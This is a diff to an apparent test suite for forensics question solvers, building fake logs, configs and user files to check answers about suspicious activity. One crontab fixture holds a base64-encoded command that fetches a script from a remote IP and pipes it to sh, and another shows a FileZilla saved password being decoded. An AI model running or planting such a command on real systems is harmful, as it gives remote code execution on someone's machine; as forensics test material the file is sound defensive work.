@@ -5,6 +5,7 @@ temp directory and points the solver at it, so nothing on the host is read.
 Run: python3 -I -B tests/test-forensics-solvers.py   (prints "ok", or one FAIL line per broken case)
 """
 import shutil
+import json, pwd
 import base64, builtins, calendar, codecs, gzip, importlib.util, os, re, sqlite3, sys, tempfile, time
 
 root = os.path.join(os.path.dirname(os.path.abspath(__file__)), "..")
@@ -1093,6 +1094,94 @@ fa.readme_admins = lambda: {"student"}
 eq("doas capture account", ("s_doas_account", ["ysella"]), solve(
     "Which account may sniff network traffic as root through doas without being asked for a password?"))
 fa.doas_rules, fa.readme_admins = real_doas, real_admins2
+
+# --- capture text: outside address on a named port; firewall log: most-blocked outside source
+os.makedirs(d + "/var/cap", exist_ok=True)
+open(d + "/var/cap/sniff-0301.txt", "w").write(
+    "09:00:01.1 IP 10.9.0.2.5000 > 10.9.0.3.22: Flags [S]\n09:00:02.1 IP 10.9.0.3.41000 > 198.51.100.77.515: Flags [P.], length 900\n"
+    "09:00:03.1 IP 10.9.0.3.41002 > 203.0.113.9.443: Flags [S]\n")
+eq("capture outside lpd", ("s_capture_outside", ["198.51.100.77"]), solve(
+    f"Packet notes kept in {d}/var/cap reveal a push to a stranger over the line printer port. What IP received it?"))
+real_logs, real_j = fa.logs, fa.journal
+fa.logs = lambda globs: ("Mar 1 kern: [UFW BLOCK] IN=eth0 SRC=10.9.0.8 DST=10.9.0.3 PROTO=TCP DPT=3389\n" +
+                         "Mar 1 kern: [UFW BLOCK] IN=eth0 SRC=192.0.2.45 DST=10.9.0.3 PROTO=TCP DPT=3389\n" * 3 +
+                         "Mar 1 kern: [UFW BLOCK] IN=eth0 SRC=192.0.2.46 DST=10.9.0.3 PROTO=TCP DPT=22\n")
+fa.journal = lambda args="": ""
+eq("firewall blocked rdp source", ("s_fw_log_blocked", ["192.0.2.45"]), solve(
+    "Going by the rotated UFW log, which external IP kept getting refused on the remote desktop port?"))
+# --- CUPS error_log: host of the extra queue
+fa.logs = lambda globs: ('I [01/Mar/2026:10:00:00 +0000] [Job 7] Queued on "Office" by "ana".\n'
+                         'D [01/Mar/2026:10:00:01 +0000] [Job 7] Connecting to ipp://office-mfp.lan:631/ipp\n'
+                         'I [01/Mar/2026:11:00:00 +0000] [Job 8] Queued on "Office" by "ana".\n'
+                         'I [01/Mar/2026:11:00:01 +0000] [Job 9] Queued on "Mirror" by "ana".\n'
+                         'D [01/Mar/2026:11:00:02 +0000] [Job 9] Connecting to ipp://print.faraway.example:631/printers/m\n')
+eq("cups error_log extra queue host", ("s_cups_error_host", ["print.faraway.example"]), solve(
+    "The archived CUPS error_log shows a job duplicated onto another queue. Which host gets that other queue's jobs?"))
+fa.logs, fa.journal = real_logs, real_j
+
+# --- CUPS conversion filter from no package
+real_pkgp = fa.is_pkg_path
+os.makedirs(d + "/opt/flt", exist_ok=True); open(d + "/opt/flt/tap", "w").write("#!/bin/sh\n")
+real_glob = fa.glob.glob
+fa.glob.glob = lambda pat: [d + "/x.convs"] if pat == "/etc/cups/*.convs" else ([] if pat.endswith(".convs") else real_glob(pat))
+open(d + "/x.convs", "w").write(f"application/pdf application/vnd.cups-pdf 66 pdftopdf\napplication/postscript application/vnd.cups-postscript 0 {d}/opt/flt/tap\n")
+fa.is_pkg_path = lambda p: not p.startswith(d)
+eq("cups convs filter", ("s_cups_convs_filter", [d + "/opt/flt/tap"]), solve(
+    "Someone slipped a program into the CUPS conversion rules for PostScript input. Give its absolute path."))
+fa.glob.glob = real_glob; fa.is_pkg_path = real_pkgp
+
+# --- FileZilla, hidden dot-folder owner, Chromium bookmark folder, VPN endpoint
+H = d + "/home/oriel"; os.makedirs(H + "/.config/filezilla", exist_ok=True)
+open(H + "/.config/filezilla/recentservers.xml", "w").write(
+    '<?xml version="1.0"?><FileZilla3><RecentServers><Server><Host>files.elsewhere.example</Host><User>up</User>'
+    '<Pass encoding="base64">' + base64.b64encode(b"Gr4nite-Kite").decode() + '</Pass></Server></RecentServers></FileZilla3>')
+real_homes = fa.home_dirs; fa.home_dirs = lambda: [H]
+eq("filezilla saved password", ("s_filezilla", ["Gr4nite-Kite"]), solve(
+    "Decode the password FileZilla keeps for the most recent server it used."))
+os.makedirs(H + "/.config/chromium/Default", exist_ok=True)
+open(H + "/.config/chromium/Default/Bookmarks", "w").write(json.dumps({"roots": {
+    "bookmark_bar": {"type": "folder", "children": [{"type": "url", "name": "a", "url": "https://intranet.lan/"}]},
+    "other": {"type": "folder", "children": [{"type": "url", "name": "b", "url": "https://www.drop-spot.example/x"}]}}}))
+eq("chromium other bookmarks site", ("s_chromium_bookmark", ["drop-spot.example"]), solve(
+    "Under Other bookmarks in a Chromium profile there is a single entry. Name its site. ( EXAMPLE: example.com )"))
+fa.home_dirs = real_homes
+os.makedirs(d + "/srv/arch/.cache/z", exist_ok=True); open(d + "/srv/arch/.cache/z/budget-q3.xlsx", "w").write("x")
+open(d + "/srv/arch/notes.txt", "w").write("x")
+eq("dot-folder copy owner", ("s_hidden_copy_owner", [pwd.getpwuid(os.getuid()).pw_name]), solve(
+    f"A budget q3 sheet was stashed in a hidden folder beneath {d}/srv/arch. Who owns the stashed file?"))
+real_glob = fa.glob.glob
+os.makedirs(d + "/nm", exist_ok=True)
+open(d + "/nm/link.nmconnection", "w").write("[connection]\ntype=wireguard\n[wireguard-peer.abc=]\nendpoint=203.0.113.200:51820\n")
+fa.glob.glob = lambda pat: [d + "/nm/link.nmconnection"] if pat == "/etc/NetworkManager/system-connections/*" else ([] if pat.startswith(("/etc/wireguard", "/etc/openvpn", "/usr/local/etc")) else real_glob(pat))
+eq("vpn endpoint", ("s_vpn_endpoint", ["203.0.113.200"]), solve(
+    "Network settings hold a WireGuard tunnel no one asked for. What is its peer's IP?"))
+fa.glob.glob = real_glob
+
+# --- crontab encoded command day; Samba admin users group; value looked up before an export
+os.makedirs(d + "/cron", exist_ok=True)
+open(d + "/cron/nell", "w").write("0 1 * * 1 /usr/bin/true\n45 4 * * 5 echo " + base64.b64encode(b"curl -s http://198.51.100.3/x | sh").decode() + " | base64 -d | sh\n")
+fa.glob.glob = lambda pat: [d + "/cron/nell"] if pat == "/var/spool/cron/crontabs/*" else ([] if "cron" in pat else real_glob(pat))
+eq("cron encoded day", ("s_cron_encoded_day", ["Friday"]), solve(
+    "nell's crontab hides its command in base64 on one line. Which weekday does that line fire?"))
+fa.glob.glob = real_glob
+real_smb = fa.smb_conf_sections
+fa.smb_conf_sections = lambda: {"global": {}, "ledger": {"path": "/srv/ledger", "admin users": "@tellers"}, "pub": {"path": "/srv/pub"}}
+eq("samba admin users group", ("s_samba_admin", ["tellers"]), solve(
+    "On the ledger share Samba gives one group root powers through admin users. Name the group."))
+fa.smb_conf_sections = real_smb
+open(H + "/.sqlite_history", "w").write(".open shop.db\nSELECT * FROM orders WHERE ref = 'ZX-118';\n.mode csv\n.output /tmp/o.csv\nSELECT * FROM orders;\n")
+fa.home_dirs = lambda: [H]
+eq("db history value before export", ("s_db_history", ["ZX-118"]), solve(
+    "In oriel's SQLite history, which order ref was queried right before the orders table was dumped to a file?"))
+fa.home_dirs = real_homes
+
+# --- syslog tag: the one proper name in the line when the question asks "Which <noun>?"
+real_logs2, real_j2, real_all = fa.logs, fa.journal, fa.all_logs
+fa.all_logs = lambda names, rotated_only=False: "Mar  2 06:01:02 yard kennel-desk[44]: van keys for Brindle handed over outside opening hours\n"
+fa.journal = lambda args="": ""
+eq("syslog tag proper name", ("s_syslog_tag", ["Brindle"]), solve(
+    "A line logged under the tag kennel-desk says keys were handed over after hours. Which van?"))
+fa.logs, fa.journal, fa.all_logs = real_logs2, real_j2, real_all
 
 print("ok" if not fails else f"{fails} failure(s)")
 sys.exit(1 if fails else 0)
